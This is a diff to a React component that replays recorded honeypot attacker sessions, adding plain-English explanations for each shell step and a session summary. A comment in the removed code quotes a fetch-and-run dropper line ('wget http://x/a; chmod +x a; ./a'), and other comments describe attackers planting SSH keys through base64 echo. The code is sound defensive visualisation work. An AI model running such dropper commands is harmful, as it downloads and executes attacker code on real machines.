@@ -4,6 +4,8 @@ import TechniqueBadge from "./TechniqueBadge";
 import { Skeleton } from "./ui/states";
 import { ChevronDownIcon, ChevronRightIcon, PauseIcon, PlayIcon, ReplayIcon, SkipIcon, TimelineIcon } from "./ui/icons";
 import { countryFlag, networkLabel } from "../lib/format";
+import { compactStep } from "../lib/steps";
+import { explainScript, startSession, summariseSession } from "../lib/explain";
 
 /**
  * Replays one real attacker session as a terminal.
@@ -18,6 +20,13 @@ import { countryFlag, networkLabel } from "../lib/format";
  * milliseconds to minutes, and a faithful replay would mostly be a still
  * image. The elapsed clock shows the true offset so the real pace is still
  * legible.
+ *
+ * Under each step sits what it does in plain English (lib/explain.js), and the
+ * header opens with the whole session in a sentence or two. Most visitors
+ * cannot read shell, and without this the replay is moving text. An
+ * explanation holds its line from the moment its step starts typing and shows
+ * when the typing ends, so nothing jumps and the pace is unchanged. A step
+ * nobody can be sure about has none.
  *
  * It animates once per featured session, then stops. A typing animation is
  * good the first time and an obstacle every time after: on a repeat visit you
@@ -58,71 +67,6 @@ const markSeen = (sessionId) => {
 // "thinking, then acting" survive.
 const gapFor = (ms) => Math.min(Math.max(Math.sqrt(Math.max(ms, 0)) * 14, 260), 1500);
 
-// Droppers push keys and binaries through `echo` as one base64 run. Shown
-// whole, one key filled the transcript, so a long run keeps its first
-// characters (enough to read "ssh-rsa AAAAB3Nza") and the rest of the step
-// stays on screen. A step still longer than MAX_COMMAND_CHARS shows its
-// opening, which is where the intent is. The full text is on hover.
-const MAX_COMMAND_CHARS = 160;
-const BLOB = /[A-Za-z0-9+/=_-]{40,}/g;
-const BLOB_KEEP = 16;
-// A whole key file pasted into an echo: its header says all there is to say.
-const PEM = /(-----BEGIN [A-Z0-9 ]+-----)[\s\S]*?-----END [A-Z0-9 ]+-----/g;
-
-/** Shortens a step for display: key files, then blobs, then the length. */
-function compact(full) {
-  let omitted = 0;
-  let text = full.replace(PEM, (block, header) => {
-    omitted += block.length - header.length;
-    return `${header}…`;
-  });
-  text = text.replace(BLOB, (run) => {
-    omitted += run.length - BLOB_KEEP;
-    return `${run.slice(0, BLOB_KEEP)}…`;
-  });
-  if (text.length > MAX_COMMAND_CHARS) {
-    omitted += text.length - MAX_COMMAND_CHARS;
-    text = `${text.slice(0, MAX_COMMAND_CHARS)}…`;
-  }
-  return { text, omitted };
-}
-
-/**
- * "cd /tmp; wget http://x/a; chmod +x a; ./a" -> its four steps.
- *
- * Attacks here usually arrive as one line of a dozen steps. Clamped as a
- * whole, the replay showed the first step and "+700 characters", which hid
- * the fetch and the run, the part worth watching. Splits on ; and newlines
- * outside quotes, so a key or a string with a semicolon in it stays whole.
- */
-function splitSteps(command) {
-  const steps = [];
-  let current = "";
-  let quote = null;
-  for (let i = 0; i < command.length; i++) {
-    const ch = command[i];
-    if (quote) {
-      if (ch === "\\" && quote === '"') {
-        current += ch + (command[i + 1] ?? "");
-        i++;
-        continue;
-      }
-      if (ch === quote) quote = null;
-      current += ch;
-    } else if (ch === "'" || ch === '"') {
-      quote = ch;
-      current += ch;
-    } else if (ch === ";" || ch === "\n") {
-      if (current.trim()) steps.push(current.trim());
-      current = "";
-    } else {
-      current += ch;
-    }
-  }
-  if (current.trim()) steps.push(current.trim());
-  return steps.length ? steps : [command];
-}
-
 const relativeTime = (ms) => {
   if (!Number.isFinite(ms) || ms < 0) return "+0.0s";
   if (ms < 60_000) return `+${(ms / 1000).toFixed(1)}s`;
@@ -157,6 +101,12 @@ const FeaturedAttack = ({ data, loading, error, mitreById, onOpenFull, className
       return true;
     });
 
+    // Whatever command follows a login, that login is the one that worked.
+    const firstCommand = events.findIndex((ev) => ev.command);
+    const workedAt = events.findLastIndex((ev, i) => i < firstCommand && !ev.command && ev.username);
+    const story = startSession();
+    let lastNote = null;
+
     const t0 = new Date(events[0].timestamp).getTime();
     return events.flatMap((ev, i) => {
       const at = new Date(ev.timestamp).getTime();
@@ -164,12 +114,22 @@ const FeaturedAttack = ({ data, loading, error, mitreById, onOpenFull, className
       const kind = ev.command ? "command" : ev.username ? "login" : "connect";
       const pieces =
         kind === "command"
-          ? splitSteps(ev.command)
-          : [kind === "login" ? `${ev.username} / ${ev.password ?? ""}` : "connection opened"];
+          ? explainScript(ev.command, story)
+          : [
+              kind === "login"
+                ? {
+                    step: `${ev.username} / ${ev.password ?? ""}`,
+                    text: i === workedAt ? "Gets in with this username and password" : "Tries this username and password",
+                  }
+                : { step: "connection opened", text: null },
+            ];
       // One line per step. The first carries the event's timing and its
       // techniques; the rest follow it as continuations.
-      return pieces.map((full, j) => {
-        const { text, omitted } = kind === "command" ? compact(full) : { text: full, omitted: 0 };
+      return pieces.map(({ step: full, text: explained }, j) => {
+        // wget, then curl for the same file: say it once.
+        const note = explained === lastNote ? null : explained;
+        if (explained) lastNote = explained;
+        const { text, omitted } = kind === "command" ? compactStep(full) : { text: full, omitted: 0 };
         return {
           kind,
           continuation: j > 0,
@@ -179,10 +139,13 @@ const FeaturedAttack = ({ data, loading, error, mitreById, onOpenFull, className
           full,
           text,
           omitted,
+          note,
         };
       });
     });
   }, [data]);
+
+  const summary = useMemo(() => summariseSession(data?.events), [data]);
 
   // Both decisions come out of a single localStorage read, taken before
   // markSeen overwrites it: whether to animate, and whether to open collapsed.
@@ -241,7 +204,7 @@ const FeaturedAttack = ({ data, loading, error, mitreById, onOpenFull, className
       // Roughly the loaded panel's height, so the replay arriving does not
       // shift the page.
       <section
-        className={`min-h-[28rem] rounded-lg border border-line bg-surface p-5 ${className}`}
+        className={`min-h-[35rem] xl:min-h-[28rem] rounded-lg border border-line bg-surface p-5 ${className}`}
         aria-label="Session replay"
       >
         <Skeleton rows={6} />
@@ -342,13 +305,14 @@ const FeaturedAttack = ({ data, loading, error, mitreById, onOpenFull, className
             {collapsed ? "Show" : "Hide"}
           </Button>
         </div>
+        {summary && <p className="basis-full max-w-3xl text-sm text-fg">{summary}</p>}
       </header>
 
       <div
         ref={scrollRef}
         id={bodyId}
         hidden={collapsed}
-        className="mx-4 mb-4 sm:mx-5 h-[16rem] xl:h-auto xl:min-h-[14rem] xl:flex-1 xl:basis-0 overflow-y-auto custom-scrollbar fade-scroll-top rounded-md border border-line bg-canvas px-3.5 py-3 font-mono text-[0.8125rem] leading-relaxed"
+        className="mx-4 mb-4 sm:mx-5 h-[16rem] xl:h-auto xl:min-h-[11rem] xl:flex-1 xl:basis-0 overflow-y-auto custom-scrollbar fade-scroll-top rounded-md border border-line bg-canvas px-3.5 py-3 font-mono text-[0.8125rem] leading-relaxed"
       >
         {visible.map((line, i) => {
           const isCurrent = i === step && !done;
@@ -382,6 +346,15 @@ const FeaturedAttack = ({ data, loading, error, mitreById, onOpenFull, className
                       <span className="inline-block w-[0.5em] h-[1em] align-text-bottom bg-accent animate-pulse ml-0.5" />
                     )}
                   </>
+                )}
+                {line.note && (
+                  <span
+                    className={`block break-normal [overflow-wrap:anywhere] pb-1.5 font-sans text-sm text-fg-muted ${
+                      isCurrent && line.kind === "command" && typed < line.text.length ? "invisible" : ""
+                    }`}
+                  >
+                    {line.note}
+                  </span>
                 )}
               </span>
             </div>
